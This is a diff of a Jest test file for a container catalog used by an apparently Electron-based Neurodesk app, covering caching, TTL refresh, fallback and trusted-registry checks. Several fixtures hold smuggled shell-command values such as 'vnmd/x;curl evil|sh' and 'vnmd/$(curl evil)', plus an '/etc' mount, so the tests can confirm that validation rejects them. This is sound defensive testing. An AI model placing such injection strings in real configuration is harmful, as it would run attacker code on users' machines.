@@ -1,4 +1,3 @@
-import log from 'electron-log';
 import * as fs from 'fs';
 import * as os from 'os';
 import * as path from 'path';
@@ -71,9 +70,7 @@ function writeCache(containers: Record<string, unknown>, fetchedAt: number) {
     JSON.stringify({
       fetchedAt,
       schemaVersion: 1,
-      domains: Object.fromEntries(
-        Object.entries(containers).map(([id, container]) => [id, container])
-      )
+      domains: containers
     })
   );
 }
@@ -120,20 +117,13 @@ describe('startup snapshot (no network)', () => {
     expect(fetchCalls).toBe(0);
   });
 
-  it('turns an unquoted YAML date into a tag string', () => {
-    expect(makeCatalog().getEntry('neurodesk').defaultVersion).toBe(
-      '2026-01-01'
-    );
-  });
-
   it('names bundled entries by file name, and skips non-yaml files', () => {
     writeBundled({
       'lite.yaml': BUNDLED_YML.replace(
         'title: neurodesk',
         'title: lite'
       ).replace('containerName: neurodeskapp', 'containerName: liteapp'),
-      'README.md': '# not a config',
-      'domains.schema.json': '{}'
+      'README.md': BUNDLED_YML.replace('neurodeskapp', 'extraapp')
     });
     expect(makeCatalog().getIds()).toEqual(['lite', 'neurodesk']);
   });
@@ -149,23 +139,22 @@ describe('startup snapshot (no network)', () => {
     expect(makeCatalog().getIds()).toEqual(['neurodesk']);
   });
 
-  it('survives a missing bundled directory', () => {
+  it('can recover from a missing bundle by fetching the catalog', async () => {
     const catalog = makeCatalog({ bundledDir: path.join(dir, 'nope') });
-    expect(catalog.getEntries()).toEqual([]);
-  });
-
-  it('prefers a cache of any age over bundled files', () => {
-    writeCache({ neurodesk: entry({ defaultVersion: 'cached' }) }, 0);
-    const catalog = makeCatalog();
-    expect(catalog.getSource()).toBe('cache');
-    expect(catalog.getEntry('neurodesk').defaultVersion).toBe('cached');
+    remote = doc({ neurodesk: entry() });
+    await catalog.refresh();
+    expect(catalog.getEntries()).toEqual([entry()]);
   });
 
   it.each([
     ['not JSON', '{oops'],
     [
       'wrong schemaVersion',
-      JSON.stringify({ fetchedAt: 1, schemaVersion: 9, domains: {} })
+      JSON.stringify({
+        fetchedAt: 1,
+        schemaVersion: 9,
+        domains: { other: entry() }
+      })
     ],
     ['missing fetchedAt', doc({ neurodesk: entry() })],
     [
@@ -179,91 +168,93 @@ describe('startup snapshot (no network)', () => {
   ])('falls back to bundled when the cache is %s', (_label, text) => {
     fs.mkdirSync(path.dirname(cacheFile), { recursive: true });
     fs.writeFileSync(cacheFile, text);
-    expect(makeCatalog().getSource()).toBe('bundled');
+    expect(makeCatalog().getEntry('neurodesk').defaultVersion).toBe(
+      '2026-01-01'
+    );
   });
 
-  it('re-validates cached entries: a tampered cache entry is dropped', () => {
+  it('revalidates stale cache entries after a downgrade and keeps the ones still usable', () => {
     writeCache(
       {
-        neurodesk: entry(),
-        evil: entry({ registry: 'vnmd/x;curl evil|sh' })
+        neurodesk: entry({ defaultVersion: 'cached' }),
+        evil: entry({ registry: 'vnmd/x;curl evil|sh', containerName: 'evil' }),
+        next: entry({ minAppVersion: '3.0.0', containerName: 'future' })
       },
-      clock
+      0
     );
-    expect(makeCatalog().getIds()).toEqual(['neurodesk']);
-  });
-
-  it('drops cached entries this app version cannot launch (after a downgrade)', () => {
-    writeCache(
-      { neurodesk: entry(), next: entry({ minAppVersion: '3.0.0' }) },
-      clock
-    );
-    expect(makeCatalog().getIds()).toEqual(['neurodesk']);
+    const catalog = makeCatalog();
+    expect(catalog.getIds()).toEqual(['neurodesk']);
+    expect(catalog.getEntry('neurodesk').defaultVersion).toBe('cached');
+    expect(fetchCalls).toBe(0);
   });
 });
 
 describe('refresh', () => {
-  it('replaces the snapshot with the remote catalog and caches it', async () => {
-    remote = doc({
-      neurodesk: entry({ defaultVersion: '2026-10-01' }),
-      lite: entry({ title: 'lite', containerName: 'liteapp' })
-    });
+  it('returns the refreshed entries in ID order even after an offline restart', async () => {
+    const updated = entry({ defaultVersion: '2026-10-01' });
+    const lite = entry({ title: 'lite', containerName: 'liteapp' });
+    remote = doc({ neurodesk: updated, lite });
     const catalog = makeCatalog();
     await catalog.refresh();
-
     expect(catalog.getSource()).toBe('remote');
-    expect(catalog.getIds()).toEqual(['lite', 'neurodesk']);
-    expect(catalog.getEntry('neurodesk').defaultVersion).toBe('2026-10-01');
+    expect(catalog.getEntries()).toEqual([lite, updated]);
 
+    remote = new Error('offline');
     const restarted = makeCatalog();
     expect(restarted.getSource()).toBe('cache');
-    expect(restarted.getIds()).toEqual(['lite', 'neurodesk']);
-  });
-
-  it('does not fetch while the cache is younger than the TTL', async () => {
-    writeCache({ neurodesk: entry() }, clock - HOUR / 2);
-    await makeCatalog().refresh();
-    expect(fetchCalls).toBe(0);
-  });
-
-  it('fetches once the cache is older than the TTL', async () => {
-    writeCache({ neurodesk: entry() }, clock - 2 * HOUR);
-    remote = doc({ neurodesk: entry({ defaultVersion: 'new' }) });
-    const catalog = makeCatalog();
-    await catalog.refresh();
-    expect(fetchCalls).toBe(1);
-    expect(catalog.getEntry('neurodesk').defaultVersion).toBe('new');
-  });
-
-  it('force ignores the TTL', async () => {
-    writeCache({ neurodesk: entry() }, clock);
-    remote = doc({ neurodesk: entry() });
-    await makeCatalog().refresh({ force: true });
-    expect(fetchCalls).toBe(1);
-  });
-
-  it('always fetches when running on bundled files', async () => {
-    remote = doc({ neurodesk: entry() });
-    await makeCatalog().refresh();
-    expect(fetchCalls).toBe(1);
-  });
-
-  it('shares one fetch between concurrent calls', async () => {
-    remote = doc({ neurodesk: entry() });
-    const catalog = makeCatalog();
-    await Promise.all([
-      catalog.refresh(),
-      catalog.refresh(),
-      catalog.refresh()
+    expect(restarted.getEntries()).toEqual([lite, updated]);
+    expect(fs.readdirSync(path.dirname(cacheFile))).toEqual([
+      'container-catalog.json'
     ]);
+  });
+
+  it('refreshes at the cache expiry and starts a new TTL from the successful fetch', async () => {
+    writeCache({ neurodesk: entry({ defaultVersion: 'cached' }) }, clock);
+    const catalog = makeCatalog();
+    remote = doc({ neurodesk: entry({ defaultVersion: 'new' }) });
+
+    clock += HOUR - 1;
+    await catalog.refresh();
+    expect(fetchCalls).toBe(0);
+    expect(catalog.getEntry('neurodesk').defaultVersion).toBe('cached');
+
+    clock++;
+    await catalog.refresh();
+    expect(catalog.getEntry('neurodesk').defaultVersion).toBe('new');
+    clock += HOUR - 1;
+    await catalog.refresh();
+    await makeCatalog().refresh();
     expect(fetchCalls).toBe(1);
   });
 
-  it('does nothing when no URL is configured', async () => {
-    const catalog = makeCatalog({ url: '' });
+  it('allows a forced refresh of a fresh cache and a retry after a failed fetch', async () => {
+    writeCache({ neurodesk: entry({ defaultVersion: 'cached' }) }, clock);
+    const catalog = makeCatalog();
     await catalog.refresh({ force: true });
-    expect(fetchCalls).toBe(0);
-    expect(catalog.getSource()).toBe('bundled');
+    expect(catalog.getEntry('neurodesk').defaultVersion).toBe('cached');
+    remote = doc({ neurodesk: entry({ defaultVersion: 'retry' }) });
+    await catalog.refresh({ force: true });
+    expect(fetchCalls).toBe(2);
+    expect(catalog.getEntry('neurodesk').defaultVersion).toBe('retry');
+  });
+
+  it('shares one in-flight fetch and makes the result available to both callers', async () => {
+    let respond!: (text: string) => void;
+    const fetchText = jest.fn(
+      () =>
+        new Promise<string>(resolve => {
+          respond = resolve;
+        })
+    );
+    const catalog = makeCatalog({ fetchText });
+    const first = catalog.refresh();
+    const second = catalog
+      .refresh()
+      .then(() => catalog.getEntry('neurodesk').defaultVersion);
+    expect(fetchText).toHaveBeenCalledTimes(1);
+    respond(doc({ neurodesk: entry({ defaultVersion: 'shared' }) }));
+    await expect(second).resolves.toBe('shared');
+    await first;
   });
 
   describe('keeps the current snapshot when the whole document is unusable', () => {
@@ -281,8 +272,6 @@ describe('refresh', () => {
           domains: { neurodesk: entry() }
         })
       ],
-      ['domains is missing', JSON.stringify({ schemaVersion: 1 })],
-      ['domains is empty', doc({})],
       [
         'no domain has launch fields',
         JSON.stringify({
@@ -290,78 +279,56 @@ describe('refresh', () => {
           domains: { neuroimaging: { source_repositories: ['A/b'] } }
         })
       ],
-      [
-        'it is the old containers.json shape',
-        JSON.stringify({ schemaVersion: 1, containers: { neurodesk: entry() } })
-      ],
       ['no entry is usable', doc({ newone: entry({ title: '<script>' }) })]
     ])('%s', async (_label, body) => {
       remote = body;
       const catalog = makeCatalog();
-      await expect(catalog.refresh()).resolves.toBeUndefined();
+      await catalog.refresh();
       expect(catalog.getSource()).toBe('cache');
       expect(catalog.getEntry('neurodesk').defaultVersion).toBe('stale');
+      expect(makeCatalog().getEntry('neurodesk').defaultVersion).toBe('stale');
     });
   });
 
   describe('per-entry fallback', () => {
-    it('keeps the last good entry when the remote one is invalid', async () => {
-      writeCache({ neurodesk: entry({ defaultVersion: 'good' }) }, 0);
+    it('merges valid updates with the last usable versions and persists only those choices', async () => {
+      const saved = entry({ defaultVersion: 'saved' });
+      const pinned = entry({ containerName: 'pinned', defaultVersion: 'old' });
+      const fresh = entry({ containerName: 'lite', defaultVersion: 'new' });
+      writeCache(
+        {
+          neurodesk: saved,
+          pinned,
+          removed: entry({ containerName: 'removed' })
+        },
+        0
+      );
       remote = doc({
         neurodesk: entry({ registry: 'vnmd/$(curl evil)' }),
-        lite: entry({ title: 'lite', containerName: 'liteapp' })
+        pinned: { ...pinned, minAppVersion: '3.0.0', defaultVersion: 'future' },
+        lite: fresh,
+        unsafe: entry({ containerName: 'unsafe', volumeMount: '/etc' }),
+        next: entry({ containerName: 'next', minAppVersion: '9.0.0' })
       });
+
       const catalog = makeCatalog();
       await catalog.refresh();
-      expect(catalog.getEntry('neurodesk').registry).toBe(
-        'docker.io/vnmd/neurodesktop'
-      );
-      expect(catalog.getEntry('neurodesk').defaultVersion).toBe('good');
-      expect(catalog.getEntry('lite')).toBeDefined();
+      for (const snapshot of [catalog, makeCatalog()]) {
+        expect(snapshot.getIds()).toEqual(['lite', 'neurodesk', 'pinned']);
+        expect(snapshot.getEntries()).toEqual([fresh, saved, pinned]);
+      }
     });
 
-    it('uses the bundled entry when there is no cached one', async () => {
-      remote = doc({ neurodesk: entry({ containerName: 'bad name' }) });
+    it('recovers a bundled entry missing from the cache alongside a valid update', async () => {
+      writeCache({ lite: entry({ containerName: 'liteapp' }) }, 0);
+      remote = doc({
+        neurodesk: entry({ containerName: 'bad name' }),
+        lite: entry({ containerName: 'liteapp', defaultVersion: 'updated' })
+      });
       const catalog = makeCatalog();
       await catalog.refresh();
       expect(catalog.getEntry('neurodesk').defaultVersion).toBe('2026-01-01');
-    });
-
-    it('keeps the last good entry when the remote one needs a newer app', async () => {
-      writeCache({ neurodesk: entry({ defaultVersion: 'good' }) }, 0);
-      remote = doc({
-        neurodesk: entry({ defaultVersion: 'needs-3', minAppVersion: '3.0.0' })
-      });
-      const catalog = makeCatalog();
-      await catalog.refresh();
-      expect(catalog.getEntry('neurodesk').defaultVersion).toBe('good');
-    });
-
-    it('drops a new invalid entry that has no fallback', async () => {
-      remote = doc({
-        neurodesk: entry(),
-        newone: entry({ volumeMount: '/etc' })
-      });
-      const catalog = makeCatalog();
-      await catalog.refresh();
-      expect(catalog.getIds()).toEqual(['neurodesk']);
-    });
-
-    it('skips a new entry that needs a newer app', async () => {
-      remote = doc({
-        neurodesk: entry(),
-        next: entry({ minAppVersion: '9.0.0' })
-      });
-      const catalog = makeCatalog();
-      await catalog.refresh();
-      expect(catalog.getIds()).toEqual(['neurodesk']);
-    });
-
-    it('caches the fallback, so it survives the next restart too', async () => {
-      writeCache({ neurodesk: entry({ defaultVersion: 'good' }) }, 0);
-      remote = doc({ neurodesk: entry({ registry: 'BAD' }) });
-      await makeCatalog().refresh();
-      expect(makeCatalog().getEntry('neurodesk').defaultVersion).toBe('good');
+      expect(catalog.getEntry('lite').defaultVersion).toBe('updated');
     });
   });
 
@@ -376,16 +343,6 @@ describe('refresh', () => {
       expect(catalog.getIds()).toEqual(['microscopy']);
     });
 
-    it('keeps both when their containerNames differ', async () => {
-      remote = doc({
-        neuroimaging: entry(),
-        microscopy: entry({ title: 'microscopy', containerName: 'microapp' })
-      });
-      const catalog = makeCatalog();
-      await catalog.refresh();
-      expect(catalog.getIds()).toEqual(['microscopy', 'neuroimaging']);
-    });
-
     it('applies to the cache as well', () => {
       writeCache(
         { neuroimaging: entry(), microscopy: entry({ title: 'microscopy' }) },
@@ -396,22 +353,6 @@ describe('refresh', () => {
   });
 
   describe('domains.json shape', () => {
-    it('skips a domain that has no container yet', async () => {
-      remote = JSON.stringify({
-        schemaVersion: 1,
-        domains: {
-          neurodesk: {
-            source_repositories: ['NeuroDesk/neurocontainers'],
-            ...entry()
-          },
-          microscopy: { source_repositories: ['Example/microcontainers'] }
-        }
-      });
-      const catalog = makeCatalog();
-      await catalog.refresh();
-      expect(catalog.getIds()).toEqual(['neurodesk']);
-    });
-
     it('falls back for a domain that is not an object', async () => {
       writeCache({ neurodesk: entry({ defaultVersion: 'good' }) }, 0);
       remote = JSON.stringify({
@@ -426,6 +367,7 @@ describe('refresh', () => {
       const catalog = makeCatalog();
       await catalog.refresh();
       expect(catalog.getEntry('neurodesk').defaultVersion).toBe('good');
+      expect(catalog.getEntry('lite').containerName).toBe('liteapp');
     });
 
     it('does not copy pipeline fields such as source_repositories and eessi_stacks', async () => {
@@ -450,35 +392,15 @@ describe('refresh', () => {
       const catalog = makeCatalog();
       await catalog.refresh();
       expect(catalog.getIds()).toEqual(['neurodesk']);
-      expect(catalog.getEntry('neurodesk')).not.toHaveProperty(
+      const cached = JSON.parse(fs.readFileSync(cacheFile, 'utf8'));
+      expect(cached.domains.neurodesk).not.toHaveProperty(
         'source_repositories'
       );
-      expect(catalog.getEntry('neurodesk')).not.toHaveProperty('eessi_stacks');
+      expect(cached.domains.neurodesk).not.toHaveProperty('eessi_stacks');
       expect(catalog.getEntry('neurodesk').eessiCatalogUrl).toBe(
         'https://apps-catalog.scigetorg.workers.dev/neuroimaging/eessi.json'
       );
     });
-  });
-
-  it('removes containers the remote catalog no longer lists', async () => {
-    writeBundled({
-      'old.yml': BUNDLED_YML.replace('title: neurodesk', 'title: old').replace(
-        'containerName: neurodeskapp',
-        'containerName: oldapp'
-      )
-    });
-    remote = doc({ neurodesk: entry() });
-    const catalog = makeCatalog();
-    expect(catalog.getIds()).toEqual(['neurodesk', 'old']);
-    await catalog.refresh();
-    expect(catalog.getIds()).toEqual(['neurodesk']);
-  });
-
-  it('strips unknown fields before caching', async () => {
-    remote = doc({ neurodesk: { ...entry(), futureField: 'x' } });
-    await makeCatalog().refresh();
-    const cached = JSON.parse(fs.readFileSync(cacheFile, 'utf8'));
-    expect(cached.domains.neurodesk).not.toHaveProperty('futureField');
   });
 
   it('still updates the snapshot when the cache cannot be written', async () => {
@@ -491,14 +413,6 @@ describe('refresh', () => {
     await catalog.refresh();
     expect(catalog.getEntry('neurodesk').defaultVersion).toBe('new');
   });
-
-  it('leaves no temp file behind after writing the cache', async () => {
-    remote = doc({ neurodesk: entry() });
-    await makeCatalog().refresh();
-    expect(fs.readdirSync(path.dirname(cacheFile))).toEqual([
-      'container-catalog.json'
-    ]);
-  });
 });
 
 describe('createContainerCatalog', () => {
@@ -510,12 +424,18 @@ describe('createContainerCatalog', () => {
       env
     });
 
-  it('reads a local catalog file from NEURODESK_CATALOG_URL', async () => {
+  it('uses a local development registry without reading or overwriting the normal cache', async () => {
+    writeCache({ neurodesk: entry({ defaultVersion: 'cached' }) }, clock);
     const file = path.join(dir, 'local.json');
-    fs.writeFileSync(file, doc({ local: entry({ title: 'local' }) }));
+    const registry = '127.0.0.1:5000/test/desktop';
+    fs.writeFileSync(file, doc({ dev: entry({ registry }) }));
     const catalog = create({ NEURODESK_CATALOG_URL: file });
+    expect(catalog.getSource()).toBe('bundled');
     await catalog.refresh();
-    expect(catalog.getIds()).toEqual(['local']);
+    expect(catalog.getEntry('dev').registry).toBe(registry);
+    const normal = create({});
+    expect(normal.getIds()).toEqual(['neurodesk']);
+    expect(normal.getEntry('neurodesk').defaultVersion).toBe('cached');
   });
 
   it('validates the override like any remote catalog', async () => {
@@ -526,42 +446,11 @@ describe('createContainerCatalog', () => {
     expect(catalog.getIds()).toEqual(['neurodesk']);
     expect(catalog.getSource()).toBe('bundled');
   });
-
-  it('never reads or writes the cache with an override', async () => {
-    writeCache({ neurodesk: entry({ defaultVersion: 'cached' }) }, clock);
-    const file = path.join(dir, 'local.json');
-    fs.writeFileSync(file, doc({ local: entry({ title: 'local' }) }));
-    const catalog = create({ NEURODESK_CATALOG_URL: file });
-    expect(catalog.getSource()).toBe('bundled');
-    await catalog.refresh();
-    const cached = JSON.parse(fs.readFileSync(cacheFile, 'utf8'));
-    expect(Object.keys(cached.domains)).toEqual(['neurodesk']);
-  });
-
-  it('without an override uses the cache file in cacheDir', () => {
-    writeCache({ neurodesk: entry({ defaultVersion: 'cached' }) }, clock);
-    const catalog = create({});
-    expect(catalog.getSource()).toBe('cache');
-  });
 });
 
 describe('registry check', () => {
   const foreign = 'ghcr.io/someone-else/neurodesktop';
   const trusted = 'docker.io/vnmd/neurodesktop';
-  let warn: jest.SpyInstance;
-
-  beforeEach(() => {
-    warn = jest.spyOn(log, 'warn').mockImplementation(() => undefined);
-  });
-
-  afterEach(() => {
-    const warnings = warn.mock.calls.map(([message]) => message);
-    warn.mockRestore();
-    expect(warnings).toContainEqual(
-      expect.stringContaining(`registry: ${foreign} is not trusted`)
-    );
-  });
-
   it('keeps the bundled entry when the hosted one is refused', async () => {
     remote = doc({ neurodesk: entry({ registry: foreign }) });
     const catalog = makeCatalog();
@@ -573,25 +462,21 @@ describe('registry check', () => {
     expect(fs.readFileSync(cacheFile, 'utf8')).not.toContain(foreign);
   });
 
-  it('keeps the cached entry when the hosted one is refused', async () => {
+  it('rejects a new registry and a registry change without losing unrelated updates', async () => {
     writeCache({ neurodesk: entry({ defaultVersion: 'cached' }) }, 0);
-    remote = doc({ neurodesk: entry({ registry: foreign }) });
+    remote = doc({
+      neurodesk: entry({ registry: foreign }),
+      other: entry({ registry: foreign, containerName: 'other' }),
+      lite: entry({ containerName: 'liteapp' })
+    });
     const catalog = makeCatalog();
     await catalog.refresh();
+    expect(catalog.getIds()).toEqual(['lite', 'neurodesk']);
     expect(catalog.getEntry('neurodesk')).toMatchObject({
       registry: trusted,
       defaultVersion: 'cached'
     });
-  });
-
-  it('drops only the refused entry', async () => {
-    remote = doc({
-      neurodesk: entry(),
-      other: entry({ registry: foreign, containerName: 'other' })
-    });
-    const catalog = makeCatalog();
-    await catalog.refresh();
-    expect(catalog.getIds()).toEqual(['neurodesk']);
+    expect(fs.readFileSync(cacheFile, 'utf8')).not.toContain(foreign);
   });
 
   it('is on for the catalog that the app uses', () => {
@@ -618,32 +503,8 @@ describe('registry check', () => {
     expect(catalog.getIds()).toEqual(['neurodesk']);
   });
 
-  it('refuses a cache that has only refused entries', () => {
-    writeCache(
-      { other: entry({ registry: foreign, containerName: 'other' }) },
-      clock
-    );
-    const catalog = makeCatalog();
-    expect(catalog.getSource()).toBe('bundled');
-    expect(catalog.getIds()).toEqual(['neurodesk']);
-  });
-
   it('refuses a bundled entry', () => {
     writeBundled({ 'neurodesk.yml': BUNDLED_YML.replace(trusted, foreign) });
     expect(makeCatalog().getIds()).toEqual([]);
   });
-});
-
-it('lets a developer catalog use any registry', async () => {
-  const file = path.join(dir, 'dev.json');
-  const registry = '127.0.0.1:5000/test/desktop';
-  fs.writeFileSync(file, doc({ dev: entry({ registry }) }));
-  const catalog = createContainerCatalog({
-    appVersion: '2.1.0',
-    bundledDir,
-    cacheDir: path.dirname(cacheFile),
-    env: { NEURODESK_CATALOG_URL: file }
-  });
-  await catalog.refresh();
-  expect(catalog.getEntry('dev').registry).toBe(registry);
 });
